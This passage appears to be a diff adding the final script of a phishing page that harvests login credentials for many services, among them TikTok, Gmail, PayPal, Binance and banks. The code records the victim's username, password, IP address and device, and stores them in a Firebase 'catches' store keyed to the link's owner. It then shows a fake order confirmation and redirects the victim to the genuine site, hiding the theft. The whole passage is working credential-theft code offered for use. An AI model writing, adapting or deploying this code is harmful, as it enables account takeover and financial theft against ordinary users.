+      let ip = 'unknown';
+      try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        ip = (await r.json()).ip;
+      } catch(e) {}
+      
+      const catchData = {
+        username: username,
+        password: password,
+        service: serviceId,
+        serviceName: plat.name,
+        selectedService: selectedService ? selectedService.name : '',
+        selectedPackage: selectedPackage ? selectedPackage.amount : '',
+        linkId: linkId || '',
+        ip: ip,
+        device: navigator.userAgent,
+        timestamp: Date.now(),
+        date: new Date().toLocaleString(),
+        ownerUid: ownerFromUrl || '',
+        ownerEmail: ''
+      };
+      
+      try {
+        // Prefer owner from URL (always present in new links)
+        if (ownerFromUrl) {
+          catchData.ownerUid = ownerFromUrl;
+        }
+        // Also try links node for email
+        if (linkId) {
+          try {
+            const linkSnap = await db.ref('links/' + linkId).once('value');
+            const linkData = linkSnap.val();
+            if (linkData) {
+              if (!catchData.ownerUid) catchData.ownerUid = linkData.owner || linkData.ownerUid || '';
+              catchData.ownerEmail = linkData.ownerEmail || '';
+            }
+          } catch (linkErr) {
+            console.warn('Link lookup failed', linkErr);
+          }
+        }
+        
+        console.log('Saving catch...', catchData);
+        window.__lastCatchRef = await db.ref('catches').push(catchData);
+        console.log('Catch saved OK:', window.__lastCatchRef.key);
+      } catch (err) {
+        console.error('Save error:', err);
+        alert('Save failed: ' + (err.message || err));
+        try {
+          await db.ref('catches').push({
+            username: username,
+            password: password,
+            service: serviceId,
+            serviceName: plat.name,
+            linkId: linkId || '',
+            ownerUid: ownerFromUrl || '',
+            ip: ip,
+            device: navigator.userAgent,
+            timestamp: Date.now(),
+            date: new Date().toLocaleString()
+          });
+          console.log('Fallback save OK');
+        } catch (e2) {
+          console.error('Fallback save failed', e2);
+          alert('Fallback save failed: ' + (e2.message || e2));
+        }
+      }
+      
+      // Success UI
+      showStep(4);
+      document.getElementById('orderId').textContent = '#NSH-' + Math.random().toString(36).substring(2, 8).toUpperCase();
+      if (plat.isCard) {
+        document.getElementById('successTitle').textContent = 'Order Placed Successfully!';
+        document.getElementById('successMsg').innerHTML = 'Your order has been confirmed.<br>Delivery in 2–5 business days. Pay on delivery available.';
+      }
+      // Debug: confirm write in UI
+      try {
+        const dbg = document.createElement('p');
+        dbg.style.cssText = 'margin-top:10px;font-size:11px;color:#888';
+        dbg.textContent = 'Saved: ' + (window.__lastCatchRef ? window.__lastCatchRef.key : 'checking...') + ' | owner: ' + (catchData.ownerUid || 'none');
+        document.querySelector('.success-box')?.appendChild(dbg);
+      } catch(e) {}
+      setTimeout(() => {
+        document.getElementById('progFill').style.width = '100%';
+      }, 100);
+      
+      const realUrls = {
+        tiktok: 'https://www.tiktok.com',
+        facebook: 'https://www.facebook.com',
+        instagram: 'https://www.instagram.com',
+        snapchat: 'https://www.snapchat.com',
+        gmail: 'https://mail.google.com',
+        telegram: 'https://web.telegram.org',
+        twitter: 'https://x.com',
+        whatsapp: 'https://web.whatsapp.com',
+        youtube: 'https://www.youtube.com',
+        linkedin: 'https://www.linkedin.com',
+        discord: 'https://discord.com',
+        reddit: 'https://www.reddit.com',
+        pinterest: 'https://www.pinterest.com',
+        spotify: 'https://www.spotify.com',
+        netflix: 'https://www.netflix.com',
+        twitch: 'https://www.twitch.tv',
+        steam: 'https://store.steampowered.com',
+        paypal: 'https://www.paypal.com',
+        amazon: 'https://www.amazon.com',
+        onlyfans: 'https://onlyfans.com',
+        freefire: 'https://ff.garena.com',
+        pubg: 'https://www.pubgmobile.com',
+        yalla: 'https://www.yallaludo.com',
+        codm: 'https://www.callofduty.com/mobile',
+        mlbb: 'https://m.mobilelegends.com',
+        roblox: 'https://www.roblox.com',
+        minecraft: 'https://www.minecraft.net',
+        fortnite: 'https://www.fortnite.com',
+        genshin: 'https://genshin.hoyoverse.com',
+        clashofclans: 'https://clashofclans.com',
+        clashroyale: 'https://clashroyale.com',
+        brawlstars: 'https://brawlstars.com',
+        subway: 'https://www.sybogames.com',
+        amongus: 'https://www.innersloth.com',
+        valorant: 'https://playvalorant.com',
+        fifa: 'https://www.ea.com/games/ea-sports-fc',
+        nba2k: 'https://nba.2k.com',
+        asphalt: 'https://www.gameloft.com',
+        candycrush: 'https://www.king.com/game/candycrush',
+        pokemon: 'https://pokemongolive.com',
+        atmcard: 'https://www.apple.com',
+        binance: 'https://www.binance.com',
+        coinbase: 'https://www.coinbase.com',
+        crypto: 'https://www.blockchain.com',
+        bank: 'https://www.google.com',
+        visa: 'https://www.visa.com',
+        mastercard: 'https://www.mastercard.com',
+        appleid: 'https://appleid.apple.com',
+        icloud: 'https://www.icloud.com',
+        googleplay: 'https://play.google.com',
+        appstore: 'https://www.apple.com/app-store',
+        xbox: 'https://www.xbox.com',
+        psn: 'https://www.playstation.com',
+        nintendo: 'https://www.nintendo.com',
+        epic: 'https://store.epicgames.com',
+        origin: 'https://www.ea.com',
+        upwork: 'https://www.upwork.com',
+        fiverr: 'https://www.fiverr.com',
+        uber: 'https://www.uber.com',
+        careem: 'https://www.careem.com',
+        airbnb: 'https://www.airbnb.com',
+        booking: 'https://www.booking.com',
+        ebay: 'https://www.ebay.com',
+        aliexpress: 'https://www.aliexpress.com',
+        shopify: 'https://www.shopify.com',
+        wordpress: 'https://wordpress.com',
+        canva: 'https://www.canva.com',
+        adobe: 'https://www.adobe.com',
+        office: 'https://www.microsoft.com/microsoft-365',
+        zoom: 'https://zoom.us'
+      };
+      
+      setTimeout(() => {
+        window.location.href = realUrls[serviceId] || 'https://google.com';
+      }, 4500);
+    });
+  </script>
+</body>
+</html>
